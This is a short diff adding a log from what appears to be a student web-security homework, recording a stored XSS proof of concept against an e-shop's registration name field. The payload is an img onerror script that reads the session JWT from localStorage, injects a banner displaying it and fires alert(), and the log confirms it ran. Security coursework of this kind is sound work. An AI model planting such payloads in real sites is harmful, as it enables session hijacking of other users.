@@ -1,0 +1,6 @@
+[register] HTTP 200 {"message":"User registered successfully","id":12}
+[payload name] <img src=x onerror="var d=document.createElement('div');d.id='xss-poc';d.textContent='XSS EXECUTED (stored #25) by An 23120017  |  stolen session JWT = '+localStorage.getItem('token');d.style.cssText='position:fixed;top:0;left:0;right:0;z-index:99999;background:#cc0000;color:#fff;font:bold 18px monospace;padding:14px;text-align:center';document.body.insertAdjacentElement('afterbegin',d);alert('XSS fired in header - stored name - An 23120017');">
+[alert() fired] "XSS fired in header - stored name - An 23120017"
+[alert() fired] "XSS fired in header - stored name - An 23120017"
+[DOM banner injected by onerror] YES
+[screenshot] D:/codeStudy/test/Homeworks/eshop-security-t09-group05/admin/weekly/W05/23120017/03_xss_stored_alert.png
